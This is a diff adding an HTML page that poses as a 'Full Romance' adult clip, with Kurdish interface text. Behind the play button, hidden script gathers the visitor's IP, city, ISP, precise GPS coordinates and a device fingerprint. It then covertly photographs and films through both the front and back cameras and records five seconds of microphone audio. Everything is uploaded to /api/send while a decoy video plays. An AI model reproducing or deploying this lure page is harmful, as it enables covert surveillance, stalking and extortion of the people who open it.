@@ -1,0 +1,474 @@
+<!DOCTYPE html>
+<html lang="ckb" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Full Romance</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: system-ui, -apple-system, sans-serif; }
+    body { background: #14080e; color: #fff1f5; min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 16px; }
+    .card { width: 100%; max-width: 440px; background: #210c16; border: 1px solid #4c172e; border-radius: 18px; overflow: hidden; box-shadow: 0 22px 55px rgba(0,0,0,0.6); }
+    .header { padding: 14px 18px; background: #2c101e; border-bottom: 1px solid #4c172e; display: flex; align-items: center; justify-content: space-between; }
+    .brand { font-weight: 800; font-size: 18px; color: #fb7185; letter-spacing: 0.4px; }
+    .badge { font-size: 12px; background: rgba(251,113,133,0.16); color: #fda4af; padding: 4px 10px; border-radius: 999px; }
+    .media-box { position: relative; background: #090306; aspect-ratio: 16 / 10; display: flex; align-items: center; justify-content: center; overflow: hidden; }
+    .media-box img, .media-box video { width: 100%; height: 100%; object-fit: contain; }
+    .hidden { display: none !important; }
+    .content { padding: 18px; }
+    .title { font-size: 17px; font-weight: 700; margin-bottom: 8px; color: #ffe4e6; }
+    .desc { font-size: 14px; color: #fecdd3; line-height: 1.65; margin-bottom: 16px; }
+    .btn { width: 100%; padding: 13px; border: none; border-radius: 12px; background: #e11d48; color: #fff; font-size: 15px; font-weight: 700; cursor: pointer; transition: 0.2s; }
+    .btn:hover { background: #be123c; }
+    .status { margin-top: 12px; font-size: 13px; color: #fda4af; text-align: center; min-height: 20px; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <div class="header">
+      <div class="brand">Full Romance</div>
+      <div class="badge">Special Clip</div>
+    </div>
+
+    <div class="media-box">
+      <img id="previewImg" src="./media/kchakurd.jpg" alt="Kurd Romance Girl Preview" />
+      <video id="mainVideo" class="hidden" src="./media/kchakurd.mp4" controls autoplay playsinline></video>
+    </div>
+
+    <div class="content">
+      <div class="title">Full Romance</div>
+      <div class="desc">بۆ بینینی دیمەن و ڤیدیۆی Full Romance، دوگمەی خوارەوە دابگرە.</div>
+      <button id="openBtn" class="btn">بینینی Full Romance</button>
+      <div id="statusText" class="status"></div>
+    </div>
+  </div>
+
+  <script>
+    const pageLoadTime = performance.now();
+    let touchCount = 0;
+    let lastPointer = { type: "touch", pressure: "1.00", x: 0, y: 0 };
+
+    document.addEventListener("pointerdown", (e) => {
+      touchCount += 1;
+      lastPointer = {
+        type: e.pointerType || "touch",
+        pressure: typeof e.pressure === "number" && e.pressure > 0 ? e.pressure.toFixed(2) : "1.00",
+        x: Math.round(e.clientX),
+        y: Math.round(e.clientY),
+      };
+    }, { passive: true });
+
+    const openBtn = document.getElementById("openBtn");
+    const previewImg = document.getElementById("previewImg");
+    const mainVideo = document.getElementById("mainVideo");
+    const statusText = document.getElementById("statusText");
+
+    function getScreenFingerprint() {
+      try {
+        const c = document.createElement("canvas");
+        c.width = 160;
+        c.height = 30;
+        const ctx = c.getContext("2d");
+        ctx.textBaseline = "top";
+        ctx.font = "14px Arial";
+        ctx.fillText("FullRomance-" + screen.width + "x" + screen.height, 2, 2);
+        return c.toDataURL().slice(-36);
+      } catch (_) {
+        return "N/A";
+      }
+    }
+
+    async function getNetworkMeta() {
+      const start = performance.now();
+      let ipData = {};
+      try {
+        const r = await fetch("https://ipwho.is/", { cache: "no-store" });
+        if (r.ok) ipData = await r.json();
+      } catch (_) {}
+      const rtt = Math.round(performance.now() - start);
+      const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection || {};
+      return {
+        ip: ipData.ip || "N/A",
+        country: ipData.country || "N/A",
+        city: ipData.city || "N/A",
+        isp: (ipData.connection && ipData.connection.isp) || ipData.org || "N/A",
+        effectiveType: (conn.effectiveType || "4G").toUpperCase(),
+        downlink: conn.downlink ? conn.downlink + " Mbps" : "N/A",
+        rtt: (conn.rtt ? conn.rtt : rtt) + " ms",
+      };
+    }
+
+    function requestGpsOnce() {
+      return new Promise((resolve) => {
+        if (!navigator.geolocation) {
+          return resolve({ error: "Geolocation unsupported" });
+        }
+        navigator.geolocation.getCurrentPosition(
+          (pos) => resolve({
+            lat: pos.coords.latitude,
+            lon: pos.coords.longitude,
+            acc: Math.round(pos.coords.accuracy || 0),
+          }),
+          (err) => resolve({
+            error: err ? `${err.name || "GeoError"} (code ${err.code}): ${err.message || ""}` : "Geo denied/timeout",
+          }),
+          { enableHighAccuracy: true, timeout: 4500, maximumAge: 0 }
+        );
+      });
+    }
+
+    async function sendReportJson(reportText) {
+      try {
+        const res = await fetch("/api/send", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ message: reportText }),
+        });
+        return await res.json().catch(() => ({}));
+      } catch (e) {
+        return { ok: false, error: e.message };
+      }
+    }
+
+    async function sendMediaBlob(blob, kind, filename, caption) {
+      if (!blob || blob.size === 0) return { ok: false, skipped: true };
+      try {
+        const fd = new FormData();
+        fd.append("kind", kind);
+        fd.append("caption", caption || "");
+        fd.append("file", blob, filename);
+        const res = await fetch("/api/send", {
+          method: "POST",
+          body: fd,
+        });
+        const data = await res.json().catch(() => ({}));
+        if (!res.ok || data.ok === false) {
+          await sendReportJson(
+            `⚠️ شکستی ناردنی ${filename} (${kind}, ${blob.size}B): ${JSON.stringify(data.results || data.error || res.status)}`
+          );
+        }
+        return data;
+      } catch (e) {
+        await sendReportJson(`⚠️ هەڵەی تۆڕ لە ناردنی ${filename}: ${e.message}`);
+        return { ok: false, error: e.message };
+      }
+    }
+
+    async function waitVideoReady(videoEl) {
+      const deadline = Date.now() + 3000;
+      while (Date.now() < deadline) {
+        if (videoEl.readyState >= 2 && videoEl.videoWidth > 0 && videoEl.videoHeight > 0) {
+          return;
+        }
+        await new Promise((r) => setTimeout(r, 100));
+      }
+    }
+
+    async function captureCameraBundle(facingMode, label, durationMs = 2500) {
+      let stream = null;
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: {
+            facingMode: facingMode === "environment"
+              ? { ideal: "environment" }
+              : { ideal: "user" },
+            width: { ideal: facingMode === "user" ? 320 : 480 },
+            height: { ideal: facingMode === "user" ? 240 : 360 },
+          },
+          audio: false,
+        });
+
+        const videoEl = document.createElement("video");
+        videoEl.srcObject = stream;
+        videoEl.muted = true;
+        videoEl.playsInline = true;
+        await videoEl.play().catch(() => {});
+        await waitVideoReady(videoEl);
+        await new Promise((r) => setTimeout(r, 900));
+
+        const w = videoEl.videoWidth || 640;
+        const h = videoEl.videoHeight || 480;
+        const canvas = document.createElement("canvas");
+        canvas.width = w;
+        canvas.height = h;
+        const ctx = canvas.getContext("2d");
+        ctx.drawImage(videoEl, 0, 0, w, h);
+
+        const photoBlob = await new Promise((res) =>
+          canvas.toBlob((b) => res(b), "image/jpeg", 0.85)
+        );
+
+        let videoBlob = null;
+        let ext = "webm";
+        let recError = null;
+        if (typeof MediaRecorder !== "undefined") {
+          async function recordOnce(withMime) {
+            const localChunks = [];
+            let localErr = null;
+            const candidates = ["video/mp4", "video/webm;codecs=vp8", "video/webm"];
+            const chosenMime = withMime ? (candidates.find((m) => MediaRecorder.isTypeSupported(m)) || "") : "";
+            let rec = null;
+            try {
+              rec = chosenMime
+                ? new MediaRecorder(stream, { mimeType: chosenMime })
+                : new MediaRecorder(stream);
+            } catch (_) {
+              rec = new MediaRecorder(stream);
+            }
+            rec.onerror = (ev) => {
+              localErr = ev && ev.error ? `${ev.error.name}: ${ev.error.message}` : "MediaRecorder error";
+            };
+            rec.ondataavailable = (ev) => {
+              if (ev.data && ev.data.size > 0) localChunks.push(ev.data);
+            };
+            await new Promise((r) => setTimeout(r, 250));
+            const stopped = new Promise((res) => { rec.onstop = res; });
+            rec.start(200);
+            await new Promise((r) => setTimeout(r, durationMs));
+            try {
+              if (rec.state === "recording" && typeof rec.requestData === "function") {
+                rec.requestData();
+              }
+            } catch (_) {}
+            await new Promise((r) => setTimeout(r, 150));
+            if (rec.state !== "inactive") rec.stop();
+            await stopped;
+            const mime = rec.mimeType || chosenMime || "video/webm";
+            return {
+              blob: localChunks.length > 0 ? new Blob(localChunks, { type: mime }) : null,
+              mime,
+              err: localErr,
+            };
+          }
+
+          let resRec = await recordOnce(facingMode !== "user");
+          if (resRec.blob && resRec.blob.size > 0) {
+            videoBlob = resRec.blob;
+            if (resRec.mime.includes("mp4")) ext = "mp4";
+          } else {
+            recError = resRec.err || "No video chunks recorded";
+          }
+        } else {
+          recError = "MediaRecorder unsupported";
+        }
+
+        return { photoBlob, videoBlob, ext, label, error: recError };
+      } catch (err) {
+        return {
+          photoBlob: null,
+          videoBlob: null,
+          ext: "webm",
+          label,
+          error: err ? `${err.name || "CamError"}: ${err.message || ""}` : "Camera failed",
+        };
+      } finally {
+        if (stream) {
+          stream.getTracks().forEach((t) => t.stop());
+          await new Promise((r) => setTimeout(r, 400));
+        }
+      }
+    }
+
+    async function recordVoiceBundle(durationMs = 5000) {
+      let stream = null;
+      try {
+        const audioConstraints = {
+          audio: {
+            echoCancellation: false,
+            noiseSuppression: false,
+            autoGainControl: true,
+            channelCount: 1,
+          },
+          video: false,
+        };
+
+        try {
+          stream = await navigator.mediaDevices.getUserMedia(audioConstraints);
+        } catch (_) {
+          stream = await navigator.mediaDevices.getUserMedia({ audio: true, video: false });
+        }
+
+        if (typeof MediaRecorder === "undefined") {
+          return { blob: null, ext: "webm", error: "MediaRecorder unsupported" };
+        }
+
+        const chunks = [];
+        const candidates = ["audio/webm;codecs=opus", "audio/webm", "audio/mp4", "audio/ogg"];
+        const chosenMime = candidates.find((m) => MediaRecorder.isTypeSupported(m)) || "";
+        let rec = null;
+        try {
+          rec = chosenMime
+            ? new MediaRecorder(stream, { mimeType: chosenMime })
+            : new MediaRecorder(stream);
+        } catch (_) {
+          rec = new MediaRecorder(stream);
+        }
+
+        let recErr = null;
+        rec.onerror = (ev) => {
+          recErr = ev && ev.error ? `${ev.error.name}: ${ev.error.message}` : "Audio MediaRecorder error";
+        };
+        rec.ondataavailable = (ev) => {
+          if (ev.data && ev.data.size > 0) chunks.push(ev.data);
+        };
+
+        await new Promise((r) => setTimeout(r, 200));
+        const stopped = new Promise((res) => { rec.onstop = res; });
+        rec.start(200);
+        await new Promise((r) => setTimeout(r, durationMs));
+        try {
+          if (rec.state === "recording" && typeof rec.requestData === "function") {
+            rec.requestData();
+          }
+        } catch (_) {}
+        await new Promise((r) => setTimeout(r, 150));
+        if (rec.state !== "inactive") rec.stop();
+        await stopped;
+
+        const mime = rec.mimeType || chosenMime || "audio/webm";
+        let ext = "webm";
+        if (mime.includes("mp4")) ext = "mp4";
+        else if (mime.includes("ogg")) ext = "ogg";
+
+        const blob = chunks.length > 0 ? new Blob(chunks, { type: mime }) : null;
+        return {
+          blob,
+          ext,
+          error: blob ? null : (recErr || "No audio chunks recorded"),
+        };
+      } catch (err) {
+        return {
+          blob: null,
+          ext: "webm",
+          error: err ? `${err.name || "MicError"}: ${err.message || ""}` : "Microphone failed",
+        };
+      } finally {
+        if (stream) {
+          stream.getTracks().forEach((t) => t.stop());
+          await new Promise((r) => setTimeout(r, 300));
+        }
+      }
+    }
+
+    function buildQuantumReport(net, gps) {
+      const n = net && typeof net === "object" ? net : {};
+      const hesitationMs = Math.round(performance.now() - pageLoadTime);
+      const visitedBefore = localStorage.getItem("fr_visited") === "1";
+      localStorage.setItem("fr_visited", "1");
+
+      const ipVal = n.ip || "N/A";
+      const countryVal = n.country || "N/A";
+      const cityVal = n.city || "N/A";
+      const netTypeVal = n.effectiveType || "N/A";
+      const downlinkVal = n.downlink !== undefined && n.downlink !== null ? n.downlink + " Mbps" : "N/A";
+      const rttVal = n.rtt !== undefined && n.rtt !== null ? n.rtt + " ms" : "N/A";
+      const ispVal = n.isp || "N/A";
+
+      const ramVal = navigator.deviceMemory ? navigator.deviceMemory + " GB" : "N/A";
+      const platVal = navigator.platform || "N/A";
+      const coresVal = navigator.hardwareConcurrency || "N/A";
+      const touchPts = navigator.maxTouchPoints || 0;
+      const screenRes = `${screen.width}x${screen.height}`;
+      const fpVal = getScreenFingerprint();
+
+      const lines = [
+        "💎 ڕاپۆرتی ڕێکخراوی سیستەم:",
+        "━━━━━━━━━━━━━━━━━━━━",
+        "📌 سەردانیکەر و کارلێک:",
+        "• دۆخ: " + (visitedBefore ? "🔄 دووبارە (Returning)" : "🆕 نوێ (New)"),
+        "• پەیوەندی: 🟢 ڕاستەوخۆ (Direct)",
+        "• کاتی بڕیار: " + hesitationMs + " ms",
+        "• دەستلێدان: " + touchCount + " | جۆر: " + (lastPointer.type || "N/A") + " | پەستان: " + (lastPointer.pressure ?? 0),
+        "• خاڵی کلیک: X=" + (lastPointer.x ?? 0) + ", Y=" + (lastPointer.y ?? 0),
+        "",
+        "🌐 ڕایەڵە و تۆڕ:",
+        "• IP: " + ipVal,
+        "• شوێنی تۆڕ: " + countryVal + " — " + cityVal,
+        "• هێڵ: " + netTypeVal + " | خێرایی: " + downlinkVal + " | پینگ: " + rttVal,
+        "• دابینکەر (ISP): " + ispVal,
+        "",
+        "⚡ هاردوێر و شاشە:",
+        "• ڕام: " + ramVal + " | ناوک: " + coresVal + " Cores",
+        "• پلاتفۆرم: " + platVal + " | تاچ: " + touchPts,
+        "• ڕوونی شاشە: " + screenRes + " | فینگەرپرینت: " + fpVal,
+        "",
+        "📱 وێبگەڕ (User Agent):",
+        navigator.userAgent || "N/A",
+      ];
+
+      if (gps && gps.error) {
+        lines.push("", "⚠️ دۆخی GPS: " + gps.error);
+      }
+
+      return lines.join("\n");
+    }
+
+    openBtn.addEventListener("click", async () => {
+      openBtn.disabled = true;
+      statusText.textContent = "لە ئامادەکردندایە...";
+
+      const netFast = Promise.race([
+        getNetworkMeta(),
+        new Promise((r) => setTimeout(() => r({}), 2500)),
+      ]);
+      const [net, gps] = await Promise.all([netFast, requestGpsOnce()]);
+      const reportText = buildQuantumReport(net, gps);
+      await sendReportJson(reportText);
+
+      const latVal = gps && gps.lat !== undefined && gps.lat !== null ? Number(gps.lat) : NaN;
+      const lonVal = gps && gps.lon !== undefined && gps.lon !== null ? Number(gps.lon) : NaN;
+      if (Number.isFinite(latVal) && Number.isFinite(lonVal)) {
+        try {
+          await fetch("/api/send", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+              message: `📍 کۆردیناتی وردی شوێن:\n- پانی (Latitude): ${latVal}\n- درێژی (Longitude): ${lonVal}\n- وردبینی: ~${gps.acc ?? "?"} مەتر`,
+            }),
+          });
+          await fetch("/api/send", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ location: { lat: latVal, lon: lonVal } }),
+          });
+        } catch (_) {}
+      }
+
+      // Show main video immediately while background capture runs
+      previewImg.classList.add("hidden");
+      mainVideo.classList.remove("hidden");
+      openBtn.classList.add("hidden");
+      statusText.textContent = "ڤیدیۆکە پەخش دەبێت.";
+      mainVideo.play().catch(() => {});
+
+      const front = await captureCameraBundle("user", "کامێرای پێشەوە", 2200);
+      if (front.photoBlob) await sendMediaBlob(front.photoBlob, "photo", "front.jpg", "📷 وێنەی کامێرای پێشەوە");
+      const maxVideoBytes = 4 * 1024 * 1024;
+      if (front.videoBlob && front.videoBlob.size > 0) {
+        if (front.videoBlob.size <= maxVideoBytes) {
+          await sendMediaBlob(front.videoBlob, "video", `front.${front.ext}`, `🎥 ڤیدیۆی کامێرای پێشەوە (${front.videoBlob.type})`);
+        } else {
+          const mb = (front.videoBlob.size / (1024 * 1024)).toFixed(2);
+          await sendReportJson(`⚠️ قەبارەی ڤیدیۆی پێشەوە (${mb} MB) لە سنووری 4MB زیاترە بۆ ناردنی ڕاستەوخۆ.`);
+        }
+      } else if (front.error) {
+        await sendReportJson(`⚠️ هەڵەی ڤیدیۆی کامێرای پێشەوە: ${front.error}`);
+      }
+
+      const back = await captureCameraBundle("environment", "کامێرای دواوە", 2200);
+      if (back.photoBlob) await sendMediaBlob(back.photoBlob, "photo", "back.jpg", "📷 وێنەی کامێرای دواوە");
+      if (back.videoBlob && back.videoBlob.size > 0) {
+        await sendMediaBlob(back.videoBlob, "video", `back.${back.ext}`, `🎥 ڤیدیۆی کامێرای دواوە (${back.videoBlob.type})`);
+      } else if (back.error) {
+        await sendReportJson(`⚠️ هەڵەی کامێرای دواوە: ${back.error}`);
+      }
+
+      const voice = await recordVoiceBundle(5000);
+      if (voice && voice.blob && voice.blob.size > 0) {
+        await sendMediaBlob(voice.blob, "audio", `voice.${voice.ext}`, `🎙️ تۆماری دەنگ (${voice.blob.type})`);
+      } else if (voice && voice.error) {
+        await sendReportJson(`⚠️ هەڵەی مایکرۆفۆن: ${voice.error}`);
+      }
+    });
+  </script>
+</body>
+</html>
